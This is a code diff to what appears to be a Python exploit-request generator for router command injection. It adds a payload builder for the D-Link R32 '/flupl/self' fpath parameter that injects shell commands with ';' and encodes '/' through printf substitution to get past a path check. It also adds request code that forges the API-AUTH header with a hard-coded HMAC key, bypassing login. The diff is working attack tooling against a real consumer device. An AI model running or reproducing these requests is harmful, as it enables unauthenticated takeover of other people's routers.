@@ -18,7 +18,10 @@ URL 规则全部原样复用：
 """
 from __future__ import annotations
 
+import hashlib
+import hmac
 import re
+import time
 import urllib.parse
 
 PAYLOADS: dict[str, list[str]] = {
@@ -109,6 +112,19 @@ def filename_payloads(cmd: str, missing_chars=None) -> list[str]:
     return forms
 
 
+def fpath_payloads(cmd: str) -> list[str]:
+    """fpath query values for the D-Link R32 /flupl/self branch.
+
+    The handler opens the source path before running cp; literal '/' in fpath
+    would make its parent directory non-existent.  Use shell command
+    substitution to construct separators only when the shell evaluates the
+    later cp command (same technique described in the public CVE-2026-136823).
+    """
+    slash = "$(printf " + chr(92) * 2 + "057)"
+    command = str(cmd or "id").strip().replace("/", slash)
+    return ["x;" + command]
+
+
 def guess_param(chain: dict) -> str:
     """猜 HTTP 参数名：source_param -> guard 里最后一个取参调用 -> 常见名 -> input。"""
     param = str(chain.get("source_param") or "").strip()
@@ -134,6 +150,8 @@ def channel_of(chain: dict) -> tuple[str, str]:
     param = str(chain.get("source_param") or "").strip()
     key = param.lower()
 
+    if "action_parameter" in api:
+        return "action_param", ""
     if "multipart_filename" in api:
         return "multipart", "filename"
     if "cookie" in key:
@@ -273,7 +291,14 @@ def build_requests(chain: dict, endpoint: dict | None = None,
     category = str(chain.get("sink_category") or "").lower()
     channel, header = channel_of(chain)
 
-    if channel == "multipart" and cmd and category in ("ci", "cmd"):
+    if channel == "action_param":
+        # Only the /flupl/self fpath handler is implemented for now. Returning
+        # no request is safer than sending an unrelated query to a guessed URL.
+        if (not cmd or category not in ("ci", "cmd") or param != "fpath"
+                or path.rstrip("/") != "/flupl/self"):
+            return []
+        values = fpath_payloads(cmd)
+    elif channel == "multipart" and cmd and category in ("ci", "cmd"):
         values = filename_payloads(cmd, (chain.get("guard_bypass") or {}).get("missing_chars"))
     elif cmd and category in ("ci", "cmd"):
         # MAC 类参数通常先过格式校验：不以 MAC 前缀开头的载荷会被直接拒绝。
@@ -288,7 +313,21 @@ def build_requests(chain: dict, endpoint: dict | None = None,
 
     requests = []
     for value in values:
-        if channel == "multipart":
+        if channel == "action_param":
+            action = path.rstrip("/").rsplit("/", 1)[-1]
+            timestamp = str(int(time.time() * 1000) % 2000000000000)
+            auth = hmac.new(b"withoutloginkey", (timestamp + action).encode(),
+                            hashlib.sha256).hexdigest().upper()
+            path_ = path + "?" + urllib.parse.urlencode({
+                "rd": "/", "query_type": "edit", "fpath": value, "fcontent": "x"})
+            body = ""
+            headers = {"Host": f"{host}:{port}",
+                       "API-ACTION": action,
+                       "API-AUTH": auth + " " + timestamp,
+                       "Connection": "close"}
+            method = "GET"
+            desc = f"action_param fpath 塞 {len(value)} 字节 命令注入"
+        elif channel == "multipart":
             # D-Link's flupl handlers use the form field name "module".
             param = "module"
             boundary = "----mangoBoundary42"
